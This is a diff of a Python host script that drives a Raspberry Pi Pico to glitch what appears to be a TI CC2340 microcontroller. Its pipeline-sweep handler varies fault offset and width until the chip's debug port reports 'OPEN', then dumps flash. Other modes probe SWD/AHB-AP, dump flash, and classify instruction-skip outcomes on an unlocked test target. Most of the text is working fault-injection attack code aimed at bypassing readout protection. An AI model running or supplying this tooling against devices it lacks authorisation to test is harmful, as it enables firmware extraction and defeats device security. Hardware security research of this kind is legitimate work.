+    omin, omax, ostep, wmin, wmax, wstep, tries = r
+    n_off = (omax - omin) // ostep + 1
+    n_wid = (wmax - wmin) // wstep + 1
+    total = n_off * n_wid * tries
+    print("[sweep] anchor=%s (cmd '%s')" % (args.pipeline_anchor, pcmd.decode()))
+    print("[sweep] offset %d..%d step %d samp (%d..%d ns), %d steps"
+          % (omin, omax, ostep, omin*4, omax*4, n_off))
+    print("[sweep] width  %d..%d step %d samp (%d..%d ns), %d steps"
+          % (wmin, wmax, wstep, wmin*4, wmax*4, n_wid))
+    print("[sweep] %d cells x %d shot(s) = %d total; CSV -> %s"
+          % (n_off*n_wid, tries, total, args.pipeline_csv))
+
+    fh = open(args.pipeline_csv, "w", newline="")
+    wr = csv.writer(fh)
+    wr.writerow(["shot", "offset_samp", "offset_ns", "width_samp", "width_ns",
+                 "fired", "idr", "flash0", "flash0_rc", "open", "fail", "raw"])
+    shot = 0; opens = 0; fires = 0; first_open = None
+    cells = {}        # (off,wid) -> [shots, fired, opens] for the ranking
+    try:
+        off = omin
+        while off <= omax:
+            wid = wmin
+            while wid <= wmax:
+                for _ in range(tries):
+                    try:
+                        reply = pico.glitch_pipeline(off, wid,
+                                    args.pipeline_settle_ms, cmd=pcmd).decode(errors="replace").strip()
+                    except TimeoutError as e:
+                        reply = "TIMEOUT:%s" % e
+                    d = parse_pipeline_reply(reply)
+                    c = cells.setdefault((off, wid), [0, 0, 0])
+                    c[0] += 1
+                    if d["fired"]: fires += 1; c[1] += 1
+                    if d["open"]:
+                        opens += 1; c[2] += 1
+                        if first_open is None: first_open = (off, wid)
+                    wr.writerow([shot, off, off*4, wid, wid*4,
+                                 "" if d["fired"] is None else int(d["fired"]),
+                                 "" if d["idr"] is None else "0x%08X" % d["idr"],
+                                 "" if d["flash0"] is None else "0x%08X" % d["flash0"],
+                                 "" if d["flash0_rc"] is None else d["flash0_rc"],
+                                 int(d["open"]), d["fail"] or "", d["raw"]])
+                    fh.flush()
+                    if d["open"]:
+                        print("[sweep][%5d/%d] off=%6d(%6dns) w=%3d(%4dns) *** OPEN *** idr=%s flash0=%s"
+                              % (shot, total, off, off*4, wid, wid*4,
+                                 "0x%08X" % d["idr"] if d["idr"] is not None else "?",
+                                 "0x%08X" % d["flash0"] if d["flash0"] is not None else "?"))
+                    else:
+                        print("[sweep][%5d/%d] off=%6d(%6dns) w=%3d(%4dns) fired=%s open=0  %s"
+                              % (shot, total, off, off*4, wid, wid*4, d["fired"], d["fail"] or ""),
+                              flush=True)
+                    shot += 1
+                    if d["open"] and not args.pipeline_continue:
+                        print("[sweep] first OPEN at offset=%dns width=%dns after %d shots"
+                              % (off*4, wid*4, shot))
+                        pipeline_dump(pico, args, tag="[sweep]")
+                        raise StopIteration
+                wid += wstep
+            off += ostep
+    except StopIteration:
+        pass
     except KeyboardInterrupt:
-        print("\n[abort] user interrupt")
+        print("\n[sweep] interrupted")
     finally:
-        print("[done] hits=%d  recoveries=%d  csv=%s" % (hits, recoveries, args.csv))
         fh.close()
-        if cls: cls.close()
-        pico.idle(); pico.close()
+    print("[sweep] done: %d shots, %d fired, %d OPEN. first_open=%s  CSV=%s"
+          % (shot, fires, opens,
+             ("off=%dns w=%dns" % (first_open[0]*4, first_open[1]*4)) if first_open else None,
+             args.pipeline_csv))
+    _sweep_write_summary(cells, args.pipeline_csv)
+
+
+# ------------------------------------------------------- --charapp handler
+def run_charapp(pico, args):
+    # Charapp-referenced 2D sweep (offset x width). Pico PORs between shots
+    # and iterates offset (outer) and width (inner). Host halts the (unlocked)
+    # target over AHB-AP after each falling edge and reads g_result for
+    # classification.
+    cls = Classifier(args.device, args.speed, args.jlink_serial)
+    cls.open()
+    cls.ensure_dp()
+
+    # Resolve offset range: explicit --charapp-omin-ns / --charapp-omax-ns
+    # take priority; otherwise fall back to --charapp-offset-ns as a single-
+    # offset sweep (one shot per width).
+    if args.charapp_omin_ns is not None and args.charapp_omax_ns is not None:
+        omin_ns = args.charapp_omin_ns
+        omax_ns = args.charapp_omax_ns
+    else:
+        omin_ns = omax_ns = args.charapp_offset_ns
+
+    omin_s   = ns_to_samp(omin_ns)
+    omax_s   = ns_to_samp(omax_ns)
+    ostep_s  = max(1, ns_to_samp(args.charapp_ostep_ns))
+    wmin_s   = ns_to_samp(args.charapp_wmin_ns)
+    wmax_s   = ns_to_samp(args.charapp_wmax_ns)
+    wstep_s  = max(1, ns_to_samp(args.charapp_wstep_ns))
+
+    if omax_s < omin_s:
+        print("[charapp] offset max (%d samp) < min (%d samp), aborting"
+              % (omax_s, omin_s)); return
+    if wmax_s < wmin_s:
+        print("[charapp] width max (%d samp) < min (%d samp), aborting"
+              % (wmax_s, wmin_s)); return
+
+    n_offsets = (omax_s - omin_s) // ostep_s + 1
+    n_widths  = (wmax_s - wmin_s) // wstep_s + 1
+    repeats   = max(1, int(args.charapp_repeats))
+    n_cells   = n_offsets * n_widths
+    total     = n_cells * repeats
+    print("[charapp] offsets %d..%d step %d samp (%d..%d ns step %d), %d steps"
+          % (omin_s, omax_s, ostep_s, omin_s*4, omax_s*4, ostep_s*4, n_offsets))
+    print("[charapp] widths  %d..%d step %d samp (%d..%d ns step %d), %d steps"
+          % (wmin_s, wmax_s, wstep_s, wmin_s*4, wmax_s*4, wstep_s*4, n_widths))
+    print("[charapp] repeats per cell: %d" % repeats)
+    print("[charapp] %d cells x %d repeats = %d shots total, CSV -> %s"
+          % (n_cells, repeats, total, args.csv))
+
+    fh = open(args.csv, "w", newline="")
+    w = csv.writer(fh)
+    w.writerow(["shot_idx",
+                "offset_samp", "offset_ns",
+                "width_samp",  "width_ns",
+                "fired", "fell",
+                "result", "done", "expect", "runs", "test",
+                "outcome"])
+
+    pico.sweep_charapp(omin_s, omax_s, ostep_s,
+                       wmin_s, wmax_s, wstep_s,
+                       args.charapp_settle_ms, args.charapp_edge_timeout_ms,
+                       repeats=repeats)
+
+    # per-axis outcome tallies for the end-of-run summary.
+    # per_off[offset_samp][outcome_name] -> int
+    per_off = {}
+    per_wid = {}
+
+    OUTCOMES = ("SKIP_1", "SKIP_FEW", "SKIP_MANY", "CORRUPT",
+                "WEDGE", "CRASH", "NORMAL", "NO_TRIGGER", "READ_FAIL")
+
+    def _bump(d, k, outcome):
+        row = d.setdefault(k, {o: 0 for o in OUTCOMES})
+        row["TOTAL"] = row.get("TOTAL", 0) + 1
+        row[outcome] = row.get(outcome, 0) + 1
+
+    hits = 0; crashes = 0; wedges = 0; normal = 0
+    shot = 0
+    try:
+        while True:
+            frame = pico.read_shot()
+            if frame is None:
+                print("[charapp] sweep complete (D.)"); break
+            offset_s_shot, width_s, flags = frame
+            fired = bool(flags & 1)
+            fell  = bool(flags & 2)
+
+            block = dict(result=0, done=0, expect=0, runs=0, test=0)
+            read_ok = False
+            for attempt in range(3):
+                try:
+                    pico.ser.timeout = 2.0
+                    cls.halt_core()
+                    block = cls.read_result_block(args.charapp_result_base)
+                    read_ok = True
+                    break
+                except Exception as ex:
+                    cls.invalidate()
+                    # Let the DP power sequencer settle before retrying.
+                    # 20 ms is enough for the CC2340 CDBG/CSYS power domain
+                    # to come back after Pico POR tears it down.
+                    time.sleep(0.02)
+                    try: cls.ensure_dp()
+                    except Exception: pass
+                    if attempt == 2:
+                        print("[charapp] read_result failed after 3 tries: %s" % ex)
+
+            r = block['result']; d = block['done']; e = block['expect']
+            # Finer classification: on the counter loop `result` is the
+            # final value of `cnt`. A pulse that skips exactly one `adds`
+            # on one iteration shifts `cnt` by ±1. Multi-iteration or
+            # control-flow skips shift it by more. Register corruption
+            # produces values far outside the counter range.
+            delta = (r - e) if (read_ok and d == 0x00C0FFEE) else None
+            if not read_ok:            outcome = "READ_FAIL"
+            elif not fired:            outcome = "NO_TRIGGER"
+            elif not fell:             outcome = "WEDGE"
+            elif d != 0x00C0FFEE:      outcome = "CRASH"
+            elif delta == 0:           outcome = "NORMAL"
+            elif abs(delta) <= 3:      outcome = "SKIP_1"     # 1-instr skip zone
+            elif abs(delta) <= 50:     outcome = "SKIP_FEW"   # few-instr window
+            elif abs(delta) <= e:      outcome = "SKIP_MANY"  # loop-level damage
+            else:                      outcome = "CORRUPT"    # register / wild value
+
+            if outcome in ("SKIP_1", "SKIP_FEW", "SKIP_MANY", "CORRUPT"):
+                hits += 1
+            elif outcome == "CRASH":   crashes += 1
+            elif outcome == "WEDGE":   wedges += 1
+            elif outcome == "NORMAL":  normal += 1
+
+            _bump(per_off, offset_s_shot, outcome)
+            _bump(per_wid, width_s,       outcome)
+
+            w.writerow([shot,
+                        offset_s_shot, offset_s_shot*4,
+                        width_s,       width_s*4,
+                        int(fired), int(fell),
+                        "0x%08X" % r, "0x%08X" % d, "0x%08X" % e,
+                        block['runs'], block['test'],
+                        outcome])
+            fh.flush()
+            print("[%5d/%d] off=%6d (%6dns) w=%3d (%4dns) %-10s "
+                  "result=%-6d done=0x%08X runs=%d"
+                  % (shot, total,
+                     offset_s_shot, offset_s_shot*4,
+                     width_s, width_s*4, outcome,
+                     r, d, block['runs']))
+
+            pico.ack_shot()            # Pico PORs → DP dies → invalidate
+            cls.invalidate()
+            # No sleep needed here — Pico's settle_ms + charapp's boot time
+            # (~200 ms before first trigger edge) give the DP ample time to
+            # come back before the next frame arrives. ensure_dp() on the
+            # next halt_core() rebuilds the link.
+            shot += 1
+    finally:
+        fh.close()
+        try: cls.close()
+        except Exception: pass
+
+    print("[charapp] done: %d shots -> normal=%d hits=%d crashes=%d wedges=%d"
+          % (shot, normal, hits, crashes, wedges))
+
+    # ---- summary tables --------------------------------------------------
+    def _rank(d, label, n=5, by="SKIP_1"):
+        # Primary sort: `by` bucket count desc. Tiebreak: total "effective"
+        # (any skip/corrupt/wedge/crash) desc. Final tiebreak: key asc.
+        def _score(item):
+            k, c = item
+            any_skip = (c.get("SKIP_1",0) + c.get("SKIP_FEW",0)
+                        + c.get("SKIP_MANY",0) + c.get("CORRUPT",0))
+            effective = any_skip + c.get("WEDGE",0) + c.get("CRASH",0)
+            return (-c.get(by, 0), -effective, k)
+        ranked = sorted(d.items(), key=_score)
+        print()
+        print("[charapp] Top %d %ss by %s count:" % (n, label, by))
+        print("  %-4s %-11s %-6s %-6s %-6s %-7s %-8s %-7s %-6s %-6s %-7s %-7s"
+              % ("Rank", label.capitalize()+" (ns)", "Samp", "Shots",
+                 "SKIP_1", "SKIP_FEW", "SKIP_MANY", "CORRUPT",
+                 "WEDGE", "CRASH", "NORMAL", "SKIP_1%"))
+        print("  " + "-" * 95)
+        top = ranked[:n]
+        for i, (k, c) in enumerate(top):
+            total = c.get("TOTAL", 0) or 1
+            print("  %-4d %-11d %-6d %-6d %-6d %-7d %-8d %-7d %-6d %-6d %-7d %6.1f%%"
+                  % (i+1, k*4, k, c.get("TOTAL",0),
+                     c.get("SKIP_1",0), c.get("SKIP_FEW",0),
+                     c.get("SKIP_MANY",0), c.get("CORRUPT",0),
+                     c.get("WEDGE",0), c.get("CRASH",0),
+                     c.get("NORMAL",0),
+                     100.0 * c.get("SKIP_1",0) / total))
+        return [(k, c) for k, c in top]
+
+    top_offs   = _rank(per_off, "offset", n=5, by="SKIP_1")
+    top_widths = _rank(per_wid, "width",  n=5, by="SKIP_1")
+
+    # ---- summary sidecar CSV --------------------------------------------
+    sum_path = args.csv.rsplit(".", 1)[0] + "_summary.csv"
+    with open(sum_path, "w", newline="") as sfh:
+        sw = csv.writer(sfh)
+        sw.writerow(["axis", "rank", "key_ns", "key_samp", "shots",
+                     "SKIP_1", "SKIP_FEW", "SKIP_MANY", "CORRUPT",
+                     "WEDGE", "CRASH", "NORMAL",
+                     "NO_TRIGGER", "READ_FAIL",
+                     "skip1_pct", "any_skip_pct"])
+        def _row(axis, rank, k, c):
+            total = c.get("TOTAL", 0) or 1
+            any_skip = (c.get("SKIP_1",0) + c.get("SKIP_FEW",0)
+                        + c.get("SKIP_MANY",0) + c.get("CORRUPT",0))
+            return [axis, rank, k*4, k, c.get("TOTAL",0),
+                    c.get("SKIP_1",0), c.get("SKIP_FEW",0),
+                    c.get("SKIP_MANY",0), c.get("CORRUPT",0),
+                    c.get("WEDGE",0), c.get("CRASH",0),
+                    c.get("NORMAL",0), c.get("NO_TRIGGER",0),
+                    c.get("READ_FAIL",0),
+                    "%.1f" % (100.0 * c.get("SKIP_1",0) / total),
+                    "%.1f" % (100.0 * any_skip         / total)]
+        for rank, (k, c) in enumerate(top_offs,   1): sw.writerow(_row("offset", rank, k, c))
+        for rank, (k, c) in enumerate(top_widths, 1): sw.writerow(_row("width",  rank, k, c))
+    print()
+    print("[charapp] summary CSV -> %s" % sum_path)
+
+
+
+# ================================================================ main
+MODES = (
+    ("tune_swd_pio",   lambda p, a: run_tune_swd_pio(p, a)),
+    ("saci_probe",     lambda p, a: _simple_reply(
+        p, "saci-probe", p.saci_probe,
+        "Pico-driven SACI over SWD (GP18=SWCLK, GP19=SWDIO)")),
+    ("blank_sweep",    lambda p, a: _simple_reply(
+        p, "blank-sweep", p.blank_sweep,
+        "Pico-driven VERIFY_MAIN blank-check, 256 sectors (read-only)")),
+    ("tools_client",   lambda p, a: _simple_reply(
+        p, "tools-client", p.tools_client,
+        "Pico-driven SACI TOOLS_CLIENT + EXIT (state-changing)")),
+    ("ahb_probe",      lambda p, a: _simple_reply(
+        p, "ahb-probe", p.ahb_probe,
+        "Pico-driven AHB-AP over SWD (GP18=SWCLK, GP19=SWDIO)")),
+    ("dump_flash",     lambda p, a: run_dump_flash(p, a)),
+    ("pipeline_sweep", lambda p, a: run_pipeline_sweep(p, a)),
+    ("pipeline",       lambda p, a: run_pipeline(p, a)),
+    ("charapp",        lambda p, a: run_charapp(p, a)),
+)
+
+
+def main():
+    ap = build_parser()
+    args = ap.parse_args()
+
+    # Guard: --pipeline-* options require a matching --pipeline or --pipeline-sweep.
+    if (any(a.startswith("--pipeline-") for a in sys.argv)
+            and not (args.pipeline or args.pipeline_sweep)):
+        ap.error("--pipeline-* options require --pipeline or --pipeline-sweep "
+                 "(did you mean to add --pipeline-sweep?)")
+
+    # Pick the selected mode BEFORE opening the Pico, so a no-mode invocation
+    # fails fast without touching the serial port.
+    handler = None
+    for attr, fn in MODES:
+        if getattr(args, attr):
+            handler = fn
+            break
+    if handler is None:
+        ap.error("no mode selected; pick one of --saci-probe / --tune-swd-pio / "
+                 "--pipeline / --pipeline-sweep / --ahb-probe / --dump-flash / "
+                 "--blank-sweep / --tools-client / --charapp (see --help).")
+
+    pico = setup_pico(args)
+    try:
+        handler(pico, args)
+    finally:
+        try: pico.close()
+        except Exception: pass
+
 
 if __name__ == "__main__":
     main()
